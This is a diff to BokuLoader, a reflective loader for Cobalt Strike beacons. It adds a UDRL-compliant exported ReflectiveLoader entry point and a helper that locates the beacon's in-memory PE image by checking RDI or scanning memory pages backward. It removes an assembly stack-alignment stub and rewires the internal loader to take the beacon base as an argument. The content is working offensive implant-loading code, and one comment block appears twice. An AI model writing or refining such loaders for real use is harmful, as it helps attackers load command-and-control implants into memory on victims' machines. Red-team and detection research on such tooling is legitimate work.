@@ -1,22 +1,71 @@
 #include "BokuLoader.h"
 
-// align stack so we don't end up crashing later with MMX registers
-__asm__(
-"Setup:\n"              
-"    push rsi\n"         // Save rsi to the stack
-"    mov  rsi, rsp\n"    // Set rsi to the current stack pointer
-"    and  rsp, 0x0FFFFFFFFFFFFFFF0\n"    // Align the stack to a 16-byte boundary
-"    sub  rsp, 0x20\n"   // Allocate 32 bytes of space on the stack
-"    call BokuLoader\n"
-"    mov  rsp, rsi\n"    // Restore the stack pointer
-"    pop  rsi\n"         // Restore the original value of rsi
-"    pop  rcx \n"        // put ret address in rcx
-"    add  rsp, 0x20\n"   // remove 32 bytes of space on the stack
-"    and  rsp, 0x0FFFFFFFFFFFFFFF0\n"    // Align the stack to a 16-byte boundary
-"    jmp  rcx \n"
-);
+// UDRL Compliance: Cobalt Strike Entry Point
+// This function provides the standard UDRL interface that Cobalt Strike expects
+#ifdef REFLECTIVEDLLINJECTION_VIA_LOADREMOTELIBRARYR
+DLLEXPORT ULONG_PTR WINAPI ReflectiveLoader( LPVOID lpParameter )
+#else
+DLLEXPORT ULONG_PTR WINAPI ReflectiveLoader( VOID )
+#endif
+{
+    PVOID raw_beaconBase = NULL;
+    
+#ifdef REFLECTIVEDLLINJECTION_VIA_LOADREMOTELIBRARYR
+    // If parameter is provided, use it as the beacon base
+    if (lpParameter) {
+        raw_beaconBase = lpParameter;
+    } else {
+        // Otherwise calculate it from the caller
+        raw_beaconBase = calculate_beacon_base_from_caller();
+    }
+#else
+    // Calculate beacon base from caller
+    raw_beaconBase = calculate_beacon_base_from_caller();
+#endif
+    
+    // Call the internal loader with the beacon base
+    return (ULONG_PTR)BokuLoader_Internal(raw_beaconBase);
+}
 
-void * BokuLoader()
+// Helper function to calculate beacon base address by walking back from caller
+static PVOID calculate_beacon_base_from_caller(VOID)
+{
+    PVOID beaconBase = returnRDI();
+    
+    // Validate that we have a valid PE header
+    if (beaconBase) {
+        IMAGE_DOS_HEADER * dos_header = (IMAGE_DOS_HEADER *)beaconBase;
+        if (dos_header->e_magic == IMAGE_DOS_SIGNATURE) {
+            IMAGE_NT_HEADERS * nt_headers = (IMAGE_NT_HEADERS *)((BYTE*)beaconBase + dos_header->e_lfanew);
+            if (nt_headers->Signature == IMAGE_NT_SIGNATURE) {
+                return beaconBase;
+            }
+        }
+    }
+    
+    // If RDI doesn't contain valid PE, try to find it by walking back
+    // This is a fallback and shouldn't normally be needed
+    PVOID testAddr = (PVOID)((ULONG_PTR)&calculate_beacon_base_from_caller & ~0xFFF);
+    for (int i = 0; i < 0x1000; i++) {
+        IMAGE_DOS_HEADER * dos_header = (IMAGE_DOS_HEADER *)testAddr;
+        if (dos_header->e_magic == IMAGE_DOS_SIGNATURE && 
+            dos_header->e_lfanew < 0x400) {
+            IMAGE_NT_HEADERS * nt_headers = (IMAGE_NT_HEADERS *)((BYTE*)testAddr + dos_header->e_lfanew);
+            if (nt_headers->Signature == IMAGE_NT_SIGNATURE) {
+                return testAddr;
+            }
+        }
+        testAddr = (PVOID)((ULONG_PTR)testAddr - 0x1000);
+    }
+    
+    return beaconBase; // Return RDI value as last resort
+}
+
+// Original BokuLoader function renamed to BokuLoader_Internal
+// This preserves all the advanced features while making the loader UDRL compliant
+// Original BokuLoader function renamed to BokuLoader_Internal
+// This preserves all the advanced features while making the loader UDRL compliant
+static PVOID BokuLoader_Internal(PVOID raw_beaconBase)
 {
     SIZE_T size;
     void * base;
@@ -28,8 +77,8 @@ void * BokuLoader()
     DWORD newprotect = 0;
     void* hMapFile          = NULL;
 
-    // Get Raw beacons base address
-    void * raw_beaconBase = returnRDI();
+    // Use the beacon base passed as parameter (UDRL compliant)
+    // No longer need to call returnRDI() - beacon base is provided
 
     HEAP_APIS heap = {0};
     getHeapApis(&heap);
